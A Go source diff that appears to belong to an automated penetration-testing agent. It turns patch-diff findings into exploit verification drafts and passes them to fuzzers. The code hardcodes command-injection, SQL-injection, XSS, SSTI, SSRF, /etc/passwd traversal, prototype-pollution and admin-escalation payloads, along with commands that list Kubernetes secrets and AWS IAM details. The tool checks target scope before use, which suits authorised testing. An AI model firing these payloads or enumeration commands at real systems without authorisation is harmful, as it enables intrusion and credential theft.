@@ -1,0 +1,282 @@
+package agent
+
+import (
+	"context"
+	"crypto/sha256"
+	"encoding/hex"
+	"encoding/json"
+	"fmt"
+	"strings"
+
+	"github.com/Autumn-27/artex/db"
+	actool "github.com/Autumn-27/norma/tool"
+)
+
+// ExploitDraft represents a domain-native Stage 2 verification plan (Draft A unpatched/bypass or Draft B regression).
+type ExploitDraft struct {
+	DraftID         string           `json:"draft_id"`
+	DraftKind       string           `json:"draft_kind"` // A_unpatched | B_regression
+	Domain          string           `json:"domain"`     // web_plugin | js_bundle | api_schema | cloud_iac | k8s | android_apk | git_repo
+	VulnClass       string           `json:"vuln_class"`
+	TargetRoute     string           `json:"target_route"`
+	Method          string           `json:"method,omitempty"`
+	Param           string           `json:"param,omitempty"`
+	ParamIn         string           `json:"param_in,omitempty"`
+	Payloads        []string         `json:"payloads,omitempty"`
+	PrereqSteps     []map[string]any `json:"prereq_steps,omitempty"`
+	SuccessCriteria string           `json:"success_criteria,omitempty"`
+	StandaloneCmd   string           `json:"standalone_cmd,omitempty"`
+	Hypothesis      string           `json:"hypothesis"`
+	FindingKind     string           `json:"finding_kind,omitempty"`
+	FilePath        string           `json:"file_path,omitempty"`
+	SymbolName      string           `json:"symbol_name,omitempty"`
+}
+
+func draftIDHash(parts ...string) string {
+	h := sha256.Sum256([]byte(strings.Join(parts, "|")))
+	return "dr_" + hex.EncodeToString(h[:6])
+}
+
+func mapFindingToVulnClass(sinkClass, findingKind string) string {
+	s := strings.ToUpper(strings.TrimSpace(sinkClass))
+	switch s {
+	case "CMDI", "RCE":
+		return "RCE"
+	case "SQLI":
+		return "SQLi"
+	case "XSS", "ANDROID_WEBVIEW":
+		return "XSS"
+	case "SSTI":
+		return "SSTI"
+	case "SSRF":
+		return "SSRF"
+	case "TRAVERSAL":
+		return "traversal"
+	case "DESER_XXE":
+		return "deserialization"
+	case "PROTOTYPE_POLLUTION":
+		return "prototype_pollution"
+	case "AUTHZ", "MASS_ASSIGNMENT_OR_PARAM":
+		return "auth"
+	default:
+		if findingKind == "weakened_check" || findingKind == "removed_guard" {
+			return "auth"
+		}
+		return "generic_invariant"
+	}
+}
+
+func synthesizeDraftPayloads(sinkClass, findingKind string) (method, param, paramIn string, payloads []string, criteria string) {
+	cls := strings.ToUpper(strings.TrimSpace(sinkClass))
+	switch cls {
+	case "CMDI", "RCE":
+		return "POST", "input", "json", []string{";id", "$(echo ARTEX_VERIFY)", "|echo ARTEX_VERIFY"}, "ARTEX_VERIFY"
+	case "SQLI":
+		return "GET", "id", "query", []string{"' OR '1'='1", "1' AND 1=1-- -", "1' WAITFOR DELAY '0:0:2'--"}, "SQL syntax"
+	case "XSS":
+		return "GET", "q", "query", []string{`"><svg/onload=alert(1)>`, `<img src=x onerror=alert(1)>`}, "alert(1)"
+	case "SSTI":
+		return "POST", "template", "json", []string{"{{1337*7331}}", "${1337*7331}", "<%= 1337*7331 %>"}, "9801547"
+	case "SSRF":
+		return "POST", "url", "json", []string{"http://127.0.0.1/", "__OAST_URL__"}, "root"
+	case "TRAVERSAL":
+		return "GET", "file", "query", []string{"../../../../etc/passwd", "..%2f..%2f..%2fetc%2fpasswd"}, "root:x:0:0"
+	case "PROTOTYPE_POLLUTION":
+		return "POST", "payload", "json", []string{`{"__proto__":{"artexPolluted":true}}`, `{"constructor":{"prototype":{"artexPolluted":true}}}`}, "artexPolluted"
+	case "AUTHZ", "NEW_ENDPOINT", "MASS_ASSIGNMENT_OR_PARAM":
+		if findingKind == "weakened_check" {
+			return "GET", "id", "query", []string{"1", "..;/admin", `{"role":"admin","is_admin":true}`}, "admin"
+		}
+		return "POST", "role", "json", []string{`{"role":"admin"}`, `{"is_admin":true}`}, "admin"
+	default:
+		return "GET", "q", "query", []string{"artex_probe_1", "artex_probe_2"}, "artex_probe"
+	}
+}
+
+func buildDraftsFromFinding(f db.PatchSemanticFinding, targetBaseURL string) []ExploitDraft {
+	route := strings.TrimSpace(f.RouteOrEntrypoint)
+	if route == "" {
+		route = "/"
+	}
+	vcls := mapFindingToVulnClass(f.SinkClass, f.FindingKind)
+	method, param, paramIn, payloads, criteria := synthesizeDraftPayloads(f.SinkClass, f.FindingKind)
+	fullTarget := route
+	if targetBaseURL != "" && strings.HasPrefix(route, "/") {
+		fullTarget = strings.TrimRight(targetBaseURL, "/") + route
+	}
+
+	var out []ExploitDraft
+	if f.FindingKind == "added_guard" || f.FindingKind == "removed_guard" || f.FindingKind == "weakened_check" {
+		invHint, _ := f.ASTDelta["inversion_hint"].(string)
+		bypassPayloads := append([]string{}, payloads...)
+		if strings.HasPrefix(route, "/") {
+			bypassPayloads = append(bypassPayloads, "..;"+route, route+"%2f", route+"/")
+		}
+		out = append(out, ExploitDraft{
+			DraftID:     draftIDHash("A", f.DomainKind, route, f.SymbolName, f.FindingKind),
+			DraftKind:   "A_unpatched",
+			Domain:      f.DomainKind,
+			VulnClass:   vcls,
+			TargetRoute: fullTarget,
+			Method:      method,
+			Param:       param,
+			ParamIn:     paramIn,
+			Payloads:    bypassPayloads,
+			PrereqSteps: []map[string]any{
+				{"step": 1, "action": "baseline_probe", "method": "GET", "url": fullTarget},
+			},
+			SuccessCriteria: criteria,
+			Hypothesis:      fmt.Sprintf("Draft A (%s bypass/unpatched): %s (%s)", f.FindingKind, f.SymbolName, invHint),
+			FindingKind:     f.FindingKind,
+			FilePath:        f.FilePath,
+			SymbolName:      f.SymbolName,
+		})
+	}
+
+	if f.FindingKind == "new_sink_regression" || f.FindingKind == "weakened_check" ||
+		f.FindingKind == "schema_drift" || f.FindingKind == "iam_widening" || f.FindingKind == "manifest_exposure" {
+		cmd := ""
+		switch f.DomainKind {
+		case "android_apk":
+			if strings.Contains(route, "provider:") {
+				auth := strings.TrimPrefix(route, "provider:")
+				cmd = fmt.Sprintf("adb shell content query --uri content://%s/", auth)
+			} else if route != "" {
+				cmd = fmt.Sprintf("adb shell am start -n '%s'", route)
+			}
+		case "k8s":
+			cmd = "kubectl auth can-i --list && kubectl get pods,secrets --all-namespaces"
+		case "cloud_iac":
+			cmd = "aws sts get-caller-identity && aws iam get-account-authorization-details"
+		}
+		out = append(out, ExploitDraft{
+			DraftID:     draftIDHash("B", f.DomainKind, route, f.SymbolName, f.FindingKind),
+			DraftKind:   "B_regression",
+			Domain:      f.DomainKind,
+			VulnClass:   vcls,
+			TargetRoute: fullTarget,
+			Method:      method,
+			Param:       param,
+			ParamIn:     paramIn,
+			Payloads:    payloads,
+			PrereqSteps: []map[string]any{
+				{"step": 1, "action": "regression_probe", "method": method, "url": fullTarget},
+			},
+			SuccessCriteria: criteria,
+			StandaloneCmd:   cmd,
+			Hypothesis:      fmt.Sprintf("Draft B (regression on patched/unknown): %s %s (%s)", f.FindingKind, f.SinkClass, f.SymbolName),
+			FindingKind:     f.FindingKind,
+			FilePath:        f.FilePath,
+			SymbolName:      f.SymbolName,
+		})
+	}
+	return out
+}
+
+// patchDraftExploits synthesizes Stage 2 Draft A + Draft B verification plans across Web/API/Cloud/Android
+// and automatically pushes typed seeds to TaskBlackboard and CRSRuntime/APIFuzzManager.
+func (t *ToolSet) patchDraftExploits() actool.CoreTool {
+	return writeTool(
+		"patch_draft_exploits",
+		"【Stage 2 双草案验证蓝图生成器（Draft A + Draft B）】基于 Stage 1 语义差分事件或 findings 列表，生成跨 Web/API/Cloud/K8s/Android 的有状态 Draft A（未修复 N-Day / 不完整补丁绕过）与 Draft B（补丁新引入 + 行回归 / 权限扩展 / 暴露组件）草案，并自动推入 TaskBlackboard 与 CRSRuntime/APIFuzzManager。",
+		obj(map[string]any{
+			"diff_event_id":   intp("可选：patch_diff_events.id（自动读取已落库 semantic findings 并更新草案）"),
+			"findings":        map[string]any{"type": "array", "items": map[string]any{"type": "object"}, "description": "可选：patch_semantic_diff 输出的 findings 数组"},
+			"target_base_url": str("可选：目标基地址，用于拼接相对路由与生成可执行脚本蓝图"),
+		}),
+		func(ctx context.Context, input json.RawMessage) (actool.Result, error) {
+			var in struct {
+				DiffEventID   int64                   `json:"diff_event_id"`
+				Findings      []db.PatchSemanticFinding `json:"findings"`
+				TargetBaseURL string                  `json:"target_base_url"`
+			}
+			if err := json.Unmarshal(input, &in); err != nil {
+				return toolErrorf("参数解析失败: %v", err), nil
+			}
+			if strings.TrimSpace(in.TargetBaseURL) != "" {
+				if ok, reason := t.authorizeWebTarget(ctx, in.TargetBaseURL); !ok {
+					return toolError("【范围安全拦截】" + reason), nil
+				}
+			}
+
+			findings := in.Findings
+			store := getPatchWatchStore(t)
+			if len(findings) == 0 && in.DiffEventID > 0 && store != nil {
+				dbList, err := store.ListSemanticFindings(ctx, in.DiffEventID)
+				if err != nil {
+					return toolErrorf("加载差分事件 findings 失败: %v", err), nil
+				}
+				findings = dbList
+			}
+			if len(findings) == 0 {
+				return toolError("请提供 diff_event_id 或非空 findings 列表"), nil
+			}
+
+			var drafts []ExploitDraft
+			var seedPatterns, seedSinks, seedRoutes []string
+			for i := range findings {
+				built := buildDraftsFromFinding(findings[i], in.TargetBaseURL)
+				for _, d := range built {
+					drafts = append(drafts, d)
+					if d.TargetRoute != "" {
+						seedRoutes = append(seedRoutes, d.TargetRoute)
+					}
+					seedSinks = append(seedSinks, d.VulnClass)
+					seedPatterns = append(seedPatterns, d.Payloads...)
+					if d.DraftKind == "A_unpatched" {
+						findings[i].DraftA = map[string]any{
+							"draft_id":     d.DraftID,
+							"draft_kind":   d.DraftKind,
+							"vuln_class":   d.VulnClass,
+							"target_route": d.TargetRoute,
+							"method":       d.Method,
+							"param":        d.Param,
+							"param_in":     d.ParamIn,
+							"payloads":     d.Payloads,
+							"hypothesis":   d.Hypothesis,
+						}
+					} else {
+						findings[i].DraftB = map[string]any{
+							"draft_id":       d.DraftID,
+							"draft_kind":     d.DraftKind,
+							"vuln_class":     d.VulnClass,
+							"target_route":   d.TargetRoute,
+							"method":         d.Method,
+							"param":          d.Param,
+							"param_in":       d.ParamIn,
+							"payloads":       d.Payloads,
+							"standalone_cmd": d.StandaloneCmd,
+							"hypothesis":     d.Hypothesis,
+						}
+					}
+				}
+			}
+			if store != nil && in.DiffEventID > 0 {
+				_ = store.SaveDiffAnalysis(ctx, in.DiffEventID, "drafted", "", map[string]any{"draft_count": len(drafts)}, findings)
+			}
+			forwarded := forwardStaticSinksToFuzzers(t, "patch_draft_exploits", seedPatterns, seedSinks, seedRoutes)
+			if t.taskID > 0 {
+				tb := GetTaskBlackboard(t.taskID)
+				for _, p := range seedPatterns {
+					if p != "" {
+						tb.RecordAttemptOutcome(AttemptOutcome{
+							Host:            extractHostFromRawURL(in.TargetBaseURL),
+							EndpointPattern: strings.Join(seedRoutes[:minInt(len(seedRoutes), 1)], ""),
+							ToolName:        "patch_draft_exploits",
+							Directive:       "Drafted patch hypothesis seed: " + p,
+						})
+						break
+					}
+				}
+			}
+
+			return jsonResult(map[string]any{
+				"status":               "drafted",
+				"diff_event_id":        in.DiffEventID,
+				"draft_count":          len(drafts),
+				"drafts":               drafts,
+				"forwarded_to_fuzzers": forwarded,
+			})
+		},
+	)
+}
